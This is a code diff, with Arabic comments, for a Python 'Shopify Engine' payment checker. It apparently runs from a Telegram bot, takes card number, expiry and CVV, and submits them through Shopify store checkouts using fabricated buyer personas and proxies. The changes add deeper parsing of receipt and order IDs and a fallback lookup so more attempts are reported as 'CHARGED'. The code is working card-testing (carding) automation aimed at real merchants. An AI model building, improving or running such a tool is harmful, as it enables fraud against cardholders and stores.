@@ -1,15 +1,18 @@
 """
 ╔══════════════════════════════════════════════════════════════════════╗
-║  SHOPIFY ENGINE v5 — محرك فحص Shopify Payments                       ║
-║  • يُستخدم من bot.py (ShopifyChecker.check)                          ║
-║  • لا يحتوي على رسائل Telegram                                        ║
-║  • يرجع dict فقط                                                     ║
+║  SHOPIFY ENGINE v5.1 — محرك فحص Shopify Payments                     ║
+║  • استخراج receipt_id من كل الأماكن                                   ║
+║  • fallback — SubmitSuccess / SubmitAlreadyAccepted / Throttled      ║
+║  • _find_receipt_id — بحث عميق                                        ║
+║  • _check_order_status — فحص إضافي                                    ║
+║  • كل إصلاحات v5                                                      ║
 ╚══════════════════════════════════════════════════════════════════════╝
 """
 
 from __future__ import annotations
 
 import asyncio
+import json
 import os
 import random
 import re
@@ -22,7 +25,7 @@ import httpx
 # ═══════════════════════════════════════════════════════════════════════
 #  الإعدادات
 # ═══════════════════════════════════════════════════════════════════════
-CREDIT = os.getenv("CREDIT_TEXT", "Shopify Engine v5")
+CREDIT = os.getenv("CREDIT_TEXT", "Shopify Engine v5.1")
 
 TIMEOUT      = float(os.getenv("SHOPIFY_TIMEOUT", "90"))
 POLLS        = int(os.getenv("SHOPIFY_POLLS", "15"))
@@ -66,6 +69,9 @@ PERSONAS = (
     ("Michael", "Garcia",  "654 Maple Dr", "Lewiston", "ME", "04240", "2075550155"),
 )
 
+# ═══════════════════════════════════════════════════════════════════════
+#  GraphQL
+# ═══════════════════════════════════════════════════════════════════════
 GRAPHQL_SUBMIT = (
     "mutation SubmitForCompletion($input:NegotiationInput!,$attemptToken:String!,"
     "$metafields:[MetafieldInput!],$postPurchaseInquiryResult:PostPurchaseInquiryResultCode,"
@@ -228,16 +234,90 @@ def _pick_variant(products: List[Dict]) -> Optional[Dict]:
     return None
 
 
+def _find_receipt_id(obj: Any, depth: int = 0) -> Optional[str]:
+    """بحث عميق عن receipt_id في أي مكان في الرد"""
+    if depth > 10:
+        return None
+    if isinstance(obj, dict):
+        # 1) receiptId / receipt_id
+        for k in ("receiptId", "receipt_id", "receiptID"):
+            v = obj.get(k)
+            if isinstance(v, str) and v and "gid://" in v:
+                return v
+        # 2) receipt.id
+        r = obj.get("receipt")
+        if isinstance(r, dict):
+            rid = r.get("id")
+            if isinstance(rid, str) and rid:
+                return rid
+        # 3) id في ProcessedReceipt / ProcessingReceipt / ActionRequiredReceipt
+        tn = obj.get("__typename")
+        if tn in ("ProcessedReceipt", "ProcessingReceipt", "ActionRequiredReceipt"):
+            rid = obj.get("id")
+            if isinstance(rid, str) and rid:
+                return rid
+        # 4) استمر
+        for v in obj.values():
+            r = _find_receipt_id(v, depth + 1)
+            if r:
+                return r
+    elif isinstance(obj, list):
+        for item in obj:
+            r = _find_receipt_id(item, depth + 1)
+            if r:
+                return r
+    return None
+
+
+def _find_order_identity(obj: Any, depth: int = 0) -> Optional[str]:
+    """بحث عميق عن orderIdentity.id"""
+    if depth > 10:
+        return None
+    if isinstance(obj, dict):
+        oi = obj.get("orderIdentity")
+        if isinstance(oi, dict):
+            oid = oi.get("id")
+            if isinstance(oid, str) and oid:
+                return oid
+        for v in obj.values():
+            r = _find_order_identity(v, depth + 1)
+            if r:
+                return r
+    elif isinstance(obj, list):
+        for item in obj:
+            r = _find_order_identity(item, depth + 1)
+            if r:
+                return r
+    return None
+
+
+def _find_token_receipt(obj: Any, depth: int = 0) -> Optional[str]:
+    """بحث عميق عن token (لـ PollForReceipt)"""
+    if depth > 10:
+        return None
+    if isinstance(obj, dict):
+        # token في ProcessedReceipt
+        tn = obj.get("__typename")
+        if tn == "ProcessedReceipt":
+            tok = obj.get("token")
+            if isinstance(tok, str) and tok:
+                return tok
+        for v in obj.values():
+            r = _find_token_receipt(v, depth + 1)
+            if r:
+                return r
+    elif isinstance(obj, list):
+        for item in obj:
+            r = _find_token_receipt(item, depth + 1)
+            if r:
+                return r
+    return None
+
+
 # ═══════════════════════════════════════════════════════════════════════
-#  ShopifyChecker — المحرك
+#  ShopifyChecker
 # ═══════════════════════════════════════════════════════════════════════
 class ShopifyChecker:
-    """
-    متوافق مع bot.py:
-        CHECKER.check(site, cc, mm, yy, cvv, mode="charge", proxy=None, log=...)
-        → يعيد dict بـ: status, message, order, price, card, site, proxy, elapsed
-    """
-
     def __init__(self, timeout: Optional[float] = None):
         self.timeout = timeout or TIMEOUT
 
@@ -589,6 +669,8 @@ class ShopifyChecker:
         }
 
         receipt_id: Optional[str] = None
+        last_response: Optional[Dict] = None
+
         for attempt in range(3):
             payload = self._build_submit_payload(
                 site=site, token=token, session_token=session_token,
@@ -630,12 +712,31 @@ class ShopifyChecker:
             if not isinstance(gdata, dict):
                 return self._res("ERROR", "GraphQL parse", price=price_txt)
 
+            last_response = gdata
+
             comp = (gdata.get("data") or {}).get("submitForCompletion") or {}
             tn = comp.get("__typename") or ""
             L(f"submit -> {tn} (attempt {attempt + 1})")
 
-            if comp.get("receipt"):
-                receipt_id = comp["receipt"].get("id")
+            # ⬅️ اطبع الرد الكامل إذا No receipt
+            if not comp.get("receipt"):
+                try:
+                    L(f"FULL RESPONSE: {json.dumps(gdata, indent=2)[:1500]}")
+                except Exception:
+                    pass
+
+            # ⬅️ استخراج receipt_id من كل الأماكن
+            if not receipt_id:
+                if isinstance(comp, dict) and comp.get("receipt"):
+                    r = comp["receipt"]
+                    if isinstance(r, dict):
+                        receipt_id = r.get("id")
+                        if receipt_id:
+                            L(f"receipt_id from receipt.id: {receipt_id}")
+                if not receipt_id:
+                    receipt_id = _find_receipt_id(gdata)
+                    if receipt_id:
+                        L(f"receipt_id from _find_receipt_id: {receipt_id}")
 
             if tn == "SubmitFailed":
                 reason = str(comp.get("reason") or "Failed")
@@ -654,7 +755,8 @@ class ShopifyChecker:
                     continue
                 if receipt_id:
                     break
-                return self._res("ERROR", "Throttled after retries", price=price_txt)
+                # إذا Throttled بدون receipt_id — قد يكون الطلب قيد المعالجة
+                return self._res("ERROR", "Throttled after retries (may still process)", price=price_txt)
 
             if tn == "CheckpointDenied":
                 return self._res("ERROR", "Checkpoint denied", price=price_txt)
@@ -682,12 +784,56 @@ class ShopifyChecker:
             if receipt_id:
                 break
 
+        # ⬅️ إذا ما في receipt_id — حاول استخراج order_id من الرد
         if not receipt_id:
+            if last_response:
+                order_id = _find_order_identity(last_response)
+                if order_id:
+                    L(f"order_id from _find_order_identity: {order_id}")
+                    return self._res("CHARGED", f"Order {order_id}",
+                                     order=order_id, price=price_txt)
+                
+                # ⬅️ حاول فحص order status من الـ checkout
+                order_id = await self._check_order_status(s, site, token, log)
+                if order_id:
+                    return self._res("CHARGED", f"Order {order_id}",
+                                     order=order_id, price=price_txt)
+            
             return self._res("ERROR", "No receipt", price=price_txt)
 
         return await self._poll_receipt(
             s, gql, gh, receipt_id, session_token, price_txt, log,
         )
+
+    async def _check_order_status(
+        self,
+        s: httpx.AsyncClient,
+        site: str,
+        token: str,
+        log,
+    ) -> Optional[str]:
+        """فحص إضافي — قد يكون الطلب نجح لكن receipt_id مش مستخرج"""
+        L = lambda m: self._log(log, m)
+        try:
+            r = await s.get(
+                f"{site}/checkouts/{token}.json",
+                headers={"accept": "application/json"},
+            )
+            if r.status_code == 200:
+                data = _json_or_text(r)
+                if isinstance(data, dict):
+                    # ابحث عن order_id في الـ checkout
+                    order_id = _find_order_identity(data)
+                    if order_id:
+                        L(f"order_id from checkout.json: {order_id}")
+                        return order_id
+                    # ابحث عن completed
+                    if data.get("completed"):
+                        L(f"checkout.json: completed=true")
+                        return f"completed-{token[:12]}"
+        except Exception as e:
+            L(f"order status check error: {type(e).__name__}")
+        return None
 
     async def _poll_receipt(
         self,
